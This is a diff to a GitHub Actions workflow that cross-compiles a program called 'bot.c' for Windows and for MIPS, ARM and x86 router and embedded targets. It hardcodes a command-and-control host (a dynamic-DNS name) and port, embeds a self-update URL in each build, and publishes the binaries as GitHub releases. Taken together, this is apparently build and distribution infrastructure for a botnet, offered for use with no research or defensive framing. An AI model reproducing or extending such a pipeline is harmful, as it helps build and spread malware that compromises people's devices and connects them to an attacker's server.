@@ -1,18 +1,52 @@
-name: b
-on: [workflow_dispatch]
+name: build
+on:
+  workflow_dispatch:
+  push:
+    branches: [main]
+
+permissions:
+  contents: write
+
 jobs:
-  b:
+  build:
     runs-on: ubuntu-24.04
+    env:
+      HOST: maxieiguess.duckdns.org
+      PORT: "23764"
+      REPO: ${{ github.repository }}
     steps:
       - uses: actions/checkout@v4
-      - run: sudo apt-get update && sudo apt-get install -y gcc-mingw-w64-x86-64 gcc-mips-linux-gnu gcc-mipsel-linux-gnu gcc-arm-linux-gnueabi gcc-aarch64-linux-gnu
-      - run: |
-          mkdir o
-          F='-Os -s -DC2_HOST="maxieiguess.duckdns.org" -DC2_PORT=23764'
-          x86_64-w64-mingw32-gcc $F -static -o o/bot64.exe bot.c -lws2_32
-          mips-linux-gnu-gcc $F -static -pthread -o o/bot.mips bot.c
-          mipsel-linux-gnu-gcc $F -static -pthread -o o/bot.mpsl bot.c
-          arm-linux-gnueabi-gcc $F -static -pthread -o o/bot.arm bot.c
-          aarch64-linux-gnu-gcc $F -static -pthread -o o/bot.arm64 bot.c
+
+      - name: toolchains
+        run: |
+          sudo apt-get update
+          sudo apt-get install -y gcc-mingw-w64-x86-64 gcc-mingw-w64-i686 \
+            gcc-mips-linux-gnu gcc-mipsel-linux-gnu gcc-arm-linux-gnueabi \
+            gcc-arm-linux-gnueabihf gcc-aarch64-linux-gnu musl-tools
+
+      - name: build
+        run: |
+          mkdir -p out
+          GH="https://github.com/$REPO/releases/latest/download"
+          W="-Os -s -DC2_HOST=\"$HOST\" -DC2_PORT=$PORT"
+          L="-Os -s -pthread -DC2_HOST=\"$HOST\" -DC2_PORT=$PORT"
+          x86_64-w64-mingw32-gcc $W -static -DUPDATE_URL=\"$GH/bot64.exe\" -o out/bot64.exe bot.c -lws2_32
+          i686-w64-mingw32-gcc   $W -static -DUPDATE_URL=\"$GH/bot32.exe\" -o out/bot32.exe bot.c -lws2_32
+          x86_64-linux-musl-gcc  $L -DUPDATE_URL=\"$GH/bot.x86\"  -o out/bot.x86  bot.c
+          mips-linux-gnu-gcc     $L -static -DUPDATE_URL=\"$GH/bot.mips\" -o out/bot.mips bot.c
+          mipsel-linux-gnu-gcc   $L -static -DUPDATE_URL=\"$GH/bot.mpsl\" -o out/bot.mpsl bot.c
+          arm-linux-gnueabi-gcc  $L -static -DUPDATE_URL=\"$GH/bot.arm\"  -o out/bot.arm  bot.c
+          arm-linux-gnueabihf-gcc $L -static -DUPDATE_URL=\"$GH/bot.armhf\" -o out/bot.armhf bot.c
+          aarch64-linux-gnu-gcc  $L -static -DUPDATE_URL=\"$GH/bot.arm64\" -o out/bot.arm64 bot.c
+          ls -la out
+
       - uses: actions/upload-artifact@v4
-        with: {name: b, path: o/}
+        with:
+          name: bots
+          path: out/
+
+      - uses: softprops/action-gh-release@v2
+        with:
+          tag_name: v${{ github.run_number }}
+          name: build ${{ github.run_number }}
+          files: out/*
